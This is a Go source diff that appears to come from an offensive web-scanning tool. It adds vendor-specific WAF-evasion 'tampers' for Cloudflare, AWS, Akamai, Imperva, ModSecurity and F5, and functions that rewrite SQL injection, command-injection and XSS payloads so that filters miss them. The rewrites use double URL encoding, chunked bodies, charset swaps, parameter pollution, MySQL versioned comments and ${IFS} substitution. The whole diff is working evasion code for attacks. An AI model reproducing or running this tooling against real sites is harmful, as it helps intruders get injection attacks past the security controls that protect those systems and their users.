@@ -218,12 +218,20 @@ func classifyWAFSignals(baseStatus, provStatus int, baseHdr, provHdr http.Header
 func defaultTampersForVendor(vendor string) []string {
 	v := strings.ToLower(vendor)
 	switch {
-	case strings.Contains(v, "cloudflare"), strings.Contains(v, "aws"):
-		return []string{"unicode_json", "double_url", "sql_inline_comment", "content_type_switch"}
+	case strings.Contains(v, "cloudflare"):
+		return []string{"json_unicode_escape", "chunked_transfer", "double_url", "charset_content_type_swap"}
+	case strings.Contains(v, "aws"):
+		return []string{"json_unicode_escape", "charset_content_type_swap", "double_url", "hpp_duplicate_param"}
+	case strings.Contains(v, "akamai"):
+		return []string{"whitespace_comment_obfuscation", "chunked_transfer", "double_url", "hpp_duplicate_param"}
+	case strings.Contains(v, "imperva"):
+		return []string{"charset_content_type_swap", "whitespace_comment_obfuscation", "json_unicode_escape", "double_url"}
 	case strings.Contains(v, "modsecurity"):
-		return []string{"sql_inline_comment", "double_url", "case_ws_mix", "hpp_duplicate"}
+		return []string{"whitespace_comment_obfuscation", "sql_inline_comment", "double_url", "hpp_duplicate_param"}
+	case strings.Contains(v, "big-ip"), strings.Contains(v, "f5"):
+		return []string{"hpp_duplicate_param", "json_unicode_escape", "chunked_transfer", "double_url"}
 	default:
-		return []string{"double_url", "unicode_json", "sql_inline_comment", "case_ws_mix", "content_type_switch"}
+		return []string{"double_url", "unicode_json", "sql_inline_comment", "case_ws_mix", "content_type_switch", "chunked_transfer", "json_unicode_escape", "charset_content_type_swap", "hpp_duplicate_param", "whitespace_comment_obfuscation"}
 	}
 }
 
@@ -261,7 +269,9 @@ func GenerateTamperPayloads(payload, vector string, styles ...string) []Tampered
 			enc := url.QueryEscape(url.QueryEscape(payload))
 			add("double_url", enc, "")
 		case "unicode_json":
-			add("unicode_json", toJSONUnicodeEscapes(payload), "application/json")
+			add("unicode_json", toJSONUnicodeEscapes(payload, false), "application/json")
+		case "json_unicode_escape":
+			add("json_unicode_escape", toJSONUnicodeEscapes(payload, true), "application/json")
 		case "sql_inline_comment":
 			if strings.Contains(lowVec, "sql") {
 				p := strings.ReplaceAll(payload, "UNION SELECT", "/*!50000UnIoN*//*!50000SeLeCt*/")
@@ -281,14 +291,55 @@ func GenerateTamperPayloads(payload, vector string, styles ...string) []Tampered
 			add("case_ws_mix", p, "")
 		case "content_type_switch":
 			add("content_type_switch_text_plain", payload, "text/plain")
+		case "charset_content_type_swap":
+			add("charset_content_type_swap", payload, "application/x-www-form-urlencoded; charset=ibm500")
+			add("charset_content_type_swap_utf16", payload, "application/json; charset=utf-16")
+		case "chunked_transfer":
+			add("chunked_transfer", formatChunkedBody(payload), "chunked")
+		case "hpp_duplicate_param", "hpp_duplicate":
+			add("hpp_duplicate_param", "1&rico_hpp="+url.QueryEscape(payload), "application/x-www-form-urlencoded")
+		case "whitespace_comment_obfuscation":
+			p := payload
+			if strings.Contains(lowVec, "sql") || strings.Contains(strings.ToUpper(payload), "SELECT") {
+				p = strings.ReplaceAll(p, "SELECT", "SeLeCt")
+				p = strings.ReplaceAll(p, "UNION", "UnIoN")
+				p = strings.ReplaceAll(p, " ", "\n/*!00000*/\t")
+			} else if strings.Contains(lowVec, "cmd") || strings.Contains(lowVec, "rce") {
+				p = strings.ReplaceAll(p, " ", "${IFS}")
+			} else {
+				p = strings.ReplaceAll(p, " ", "%0a")
+				p = strings.ReplaceAll(p, "<script", "<script/**/")
+			}
+			add("whitespace_comment_obfuscation", p, "")
 		}
 	}
 	return out
 }
 
-func toJSONUnicodeEscapes(in string) string {
+// AdaptiveWAFPlan generates prioritized tamper variants matching the detected WAF vendor.
+func AdaptiveWAFPlan(report *WAFFingerprintReport, payload, vector string) []TamperedVariant {
+	if report == nil || len(report.RecommendedTampers) == 0 {
+		return GenerateTamperPayloads(payload, vector)
+	}
+	return GenerateTamperPayloads(payload, vector, report.RecommendedTampers...)
+}
+
+func formatChunkedBody(payload string) string {
+	if len(payload) <= 3 {
+		return fmt.Sprintf("%x\r\n%s\r\n0\r\n\r\n", len(payload), payload)
+	}
+	mid := len(payload) / 2
+	p1, p2 := payload[:mid], payload[mid:]
+	return fmt.Sprintf("%x\r\n%s\r\n%x\r\n%s\r\n0\r\n\r\n", len(p1), p1, len(p2), p2)
+}
+
+func toJSONUnicodeEscapes(in string, aggressive bool) string {
 	var b strings.Builder
 	for _, r := range in {
+		if aggressive && (r == ' ' || r == '-' || r == ';' || r == '(' || r == ')' || (r >= 'a' && r <= 'z') && (r == 's' || r == 'u' || r == 'o')) {
+			fmt.Fprintf(&b, "\\u%04x", r)
+			continue
+		}
 		switch r {
 		case '<', '>', '\'', '"', '/', '=', '(':
 			fmt.Fprintf(&b, "\\u%04x", r)
